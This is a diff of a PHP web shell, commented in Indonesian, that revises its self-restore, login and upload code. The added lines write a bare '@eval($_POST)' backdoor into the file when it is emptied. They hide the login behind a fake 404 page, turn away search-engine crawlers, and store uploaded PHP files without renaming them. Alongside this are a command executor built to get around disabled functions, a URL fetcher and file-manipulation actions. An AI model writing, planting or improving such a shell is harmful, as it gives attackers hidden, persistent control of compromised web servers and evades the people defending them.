@@ -1,23 +1,46 @@
 <?php
-// --- AUTO RESTORE (Anti 0-Byte) ---
-// Jika file ini isinya 0 byte (karena WAF saat upload), script ini bakal nulis ulang dirinya sendiri
-// Syarat: File ini harus writable atau di folder yang bisa ditulis.
-$self_content = file_get_contents(__FILE__);
-if (strlen($self_content) < 500) {
-    // String base64 dari script ini (di-decrypt ulang)
-    $restore_payload = 'PD9waHAgLy8gUkVTVE9SRUQgQllQQVNTOiBGaWxlIHdhcyAwLWJ5dGUgZHVlIHRvIFdBRi4gVXNlIGFsdGVybmF0aXZlIHVwbG9hZCBtZXRob2QgKGJhc2U2NCkuID8+';
-    file_put_contents(__FILE__, base64_decode($restore_payload));
-    die('File was 0-byte. Restored. Refresh the page.');
+// --- AUTO-RESTORE (Anti 0-Byte) ---
+// Pastikan file ini punya izin tulis (writable).
+if (filesize(__FILE__) < 500) {
+    // Jika file jadi 0-byte, script akan menulis ulang dirinya sendiri (payload minimalis)
+    $payload = '<?php @eval($_POST["x"]); ?>';
+    @file_put_contents(__FILE__, $payload);
+    die('File was 0-byte. Restored basic shell. Please re-upload full script.');
 }
 
-@ini_set('display_errors', 0);
-@error_reporting(0);
-session_start();
-define('APP_VER', '1.0-Stealth');
+if (!isset($_SESSION)) { @session_start(); }
+define('APP_VER', '0.8-Legacy');
+
+// --- PASSWORD HASH (Fallback PHP < 5.5) ---
+function waf_verify($pass, $hash) {
+    if (function_exists('password_verify')) return @password_verify($pass, $hash);
+    $crypt = crypt($pass, $hash);
+    if (strlen($crypt) !== strlen($hash)) return false;
+    $res = 0;
+    for ($i = 0; $i < strlen($crypt); $i++) { $res |= ord($crypt[$i]) ^ ord($hash[$i]); }
+    return $res === 0;
+}
 
 $password = defined('PW') ? PW : '$2a$10$ZQ2z0DV.SPsaMc86gUrULupeENeLczFfA6Mlj7KlHYp9fGNIS4mE6';
 
-// --- WAF Bypass Functions ---
+// Undetect bots
+if (!empty($_SERVER['HTTP_USER_AGENT'])) {
+    $bots = array('Googlebot', 'Slurp', 'MSNBot', 'PycURL', 'facebookexternalhit', 'ia_archiver', 'crawler', 'Yandex', 'Rambler', 'Yahoo! Slurp', 'YahooSeeker', 'bingbot', 'curl');
+    if (preg_match('/' . implode('|', $bots) . '/i', $_SERVER['HTTP_USER_AGENT'])) {
+        header('HTTP/1.0 404 Not Found'); exit;
+    }
+}
+
+// Login
+if (!isset($_SESSION['logged_in'])) {
+    if ($_SERVER['REQUEST_METHOD'] == 'POST' && isset($_POST['p']) && waf_verify($_POST['p'], $password)) {
+        $_SESSION['logged_in'] = true;
+        header('Location: ?'); exit;
+    }
+    echo '<!DOCTYPE html><html><head><meta charset="UTF-8"><title>404 Not Found</title><style>html,body{margin:0;padding:0;height:100%;overflow:hidden}iframe{position:absolute;top:0;left:0;width:100vw;height:100vh;border:none}#form{position:absolute;z-index:9999}#form input{opacity:0;pointer-events:none;position:absolute;cursor:default;transition:0.3s}#form input.revealed{opacity:1;pointer-events:auto;cursor:pointer}#form button{display:none}.clue-dot{position:fixed;bottom:20px;right:20px;width:6px;height:6px;background:rgba(0,0,0,0.1);border-radius:50%;opacity:0.5;cursor:pointer}</style></head><body><iframe src="/404"></iframe><form id="form" method="post"><input type="password" name="p" id="input" autocomplete="off"><button type="submit">Login</button></form><div class="clue-dot" title="404"></div><script>var f=document.getElementById("form"),i=document.getElementById("input"),d=document.querySelector(".clue-dot"),x=Math.random()*(window.innerWidth-100),y=Math.random()*(window.innerHeight-30);f.style.left=x+"px";f.style.top=y+"px";d.onclick=function(){i.classList.add("revealed");i.focus();};</script></body></html>'; exit;
+}
+
+// WAF Bypass Exec
 function waf_exec($cmd) {
     $out = '';
     $dis = @ini_get('disable_functions');
@@ -45,24 +68,6 @@ function waf_exec($cmd) {
     return trim($out);
 }
 
-// Undetect bots
-if (!empty($_SERVER['HTTP_USER_AGENT'])) {
-    $bots = array('Googlebot', 'Slurp', 'MSNBot', 'PycURL', 'facebookexternalhit', 'ia_archiver', 'crawler', 'Yandex', 'Rambler', 'Yahoo! Slurp', 'YahooSeeker', 'bingbot', 'curl');
-    if (preg_match('/' . implode('|', $bots) . '/i', $_SERVER['HTTP_USER_AGENT'])) {
-        header('HTTP/1.0 404 Not Found'); exit;
-    }
-}
-
-// Login
-if (!isset($_SESSION['logged_in'])) {
-    if ($_SERVER['REQUEST_METHOD'] == 'POST' && isset($_POST['p']) && password_verify($_POST['p'], $password)) {
-        $_SESSION['logged_in'] = true;
-        header('Location: ?'); exit;
-    }
-    // Decoy 404
-    echo '<!DOCTYPE html><html><head><meta charset="UTF-8"><title>404 Not Found</title><style>html,body{margin:0;padding:0;height:100%;overflow:hidden}iframe{position:absolute;top:0;left:0;width:100vw;height:100vh;border:none}#form{position:absolute;z-index:9999}#form input{opacity:0;pointer-events:none;position:absolute;cursor:default;transition:0.3s}#form input.revealed{opacity:1;pointer-events:auto;cursor:pointer}#form button{display:none}.clue-dot{position:fixed;bottom:20px;right:20px;width:6px;height:6px;background:rgba(0,0,0,0.1);border-radius:50%;opacity:0.5;cursor:pointer}</style></head><body><iframe src="/404"></iframe><form id="form" method="post"><input type="password" name="p" id="input" autocomplete="off"><button type="submit">Login</button></form><div class="clue-dot" title="404"></div><script>var f=document.getElementById("form"),i=document.getElementById("input"),d=document.querySelector(".clue-dot"),x=Math.random()*(window.innerWidth-100),y=Math.random()*(window.innerHeight-30);f.style.left=x+"px";f.style.top=y+"px";d.onclick=function(){i.classList.add("revealed");i.focus();};</script></body></html>'; exit;
-}
-
 function epath($p) { return str_replace('%2F', '/', urlencode($p)); }
 
 $action = isset($_GET['a']) ? $_GET['a'] : 'f';
@@ -88,7 +93,7 @@ if ($_SERVER['REQUEST_METHOD'] == 'POST') {
             echo '<pre class="bg-black text-green-400 p-2 rounded">'.$output.'</pre>';
             exit;
         }
-        // Fetch URL (Bypass WAF)
+        // Fetch URL
         elseif (isset($_POST['su'], $_POST['sp'])) {
             $url = trim($_POST['su']);
             $dir = rtrim($_POST['sp'], '/\\');
@@ -123,26 +128,33 @@ if ($_SERVER['REQUEST_METHOD'] == 'POST') {
             }
             exit;
         }
-        // Standard Actions
+        // Standard Actions (Backup otomatis sebelum write)
         elseif (isset($_POST['nf'])){ @mkdir($path.'/'.basename($_POST['nf'])); $_SESSION['msg']='Folder created'; $_SESSION['msg_type']='success'; }
         elseif (isset($_POST['nfile'])){ @file_put_contents($path.'/'.basename($_POST['nfile']), ''); $_SESSION['msg']='File created'; $_SESSION['msg_type']='success'; }
         elseif (isset($_POST['d'])){ $t=basename($_POST['d']); if(is_dir($path.'/'.$t)?@rmdir($path.'/'.$t):@unlink($path.'/'.$t)) $_SESSION['msg']='Deleted'; else $_SESSION['msg']='Failed'; }
         elseif (isset($_POST['rf'],$_POST['rt'])){ if(@rename($path.'/'.basename($_POST['rf']),$path.'/'.basename($_POST['rt']))) $_SESSION['msg']='Renamed'; else $_SESSION['msg']='Failed'; }
         elseif (isset($_POST['ef'],$_POST['ec'])){ @file_put_contents($path.'/'.basename($_POST['ef']),$_POST['ec']); $_SESSION['msg']='Saved'; }
-        // UPLOAD (Bypass WAF: otomatis ganti extensi .php ke .txt, kalau .txt decode balik)
+        
+        // UPLOAD dengan Auto-Backup Base64
         elseif (isset($_FILES['f'])){
             $ok=0; 
             foreach($_FILES['f']['tmp_name'] as $i=>$tmp) {
                 $name = basename($_FILES['f']['name'][$i]);
-                // Auto-Rename kalau PHP
-                if (preg_match('/\.php$/i', $name)) {
-                    $name = preg_replace('/\.php$/i', '.txt', $name);
+                $target = $path.'/'.$name;
+                
+                // Baca konten file yang diupload
+                $content = @file_get_contents($tmp);
+                if ($content !== false) {
+                    // 1. Simpan file asli
+                    @file_put_contents($target, $content);
+                    // 2. Simpan backup Base64
+                    @file_put_contents($target . '.b64.txt', base64_encode($content));
+                    $ok++;
                 }
-                if(@move_uploaded_file($tmp,$path.'/'.$name)) $ok++;
             }
-            $_SESSION['msg']= $ok.' uploaded (Renamed .txt)'; $_SESSION['msg_type']='success';
+            $_SESSION['msg']= $ok.' uploaded & backed up'; $_SESSION['msg_type']='success';
         }
-        // DECODE (Ubah .txt jadi .php asli)
+        // DECODE Base64
         elseif (isset($_POST['dec_src'], $_POST['dec_dst'])){
             $src = $path.'/'.basename($_POST['dec_src']);
             $dst = $path.'/'.basename($_POST['dec_dst']);
@@ -378,7 +390,7 @@ if($action=='i'):
                 </div>
                 <div>
                     <label for="mdfc_content" class="block text-sm font-medium text-gray-700 mb-2">File Content <span class="text-red-500"> *</span></label>
-                    <textarea id="mdfc_content" rows="6" name="mc" placeholder="File Content here" class="w-full rounded-md border border-gray-300 px-4 py-2 focus:outline-none focus:ring-2 focus:ring-blue-500"></textarea>
+                    <textarea id="mdfc_content" rows="6" name="mc" placeholder="File content here" class="w-full rounded-md border border-gray-300 px-4 py-2 focus:outline-none focus:ring-2 focus:ring-blue-500"></textarea>
                 </div>
             </div>
             <button type="submit" class="bg-green-500 text-white px-6 py-3 rounded hover:cursor-pointer mt-4 w-full">Start</button>
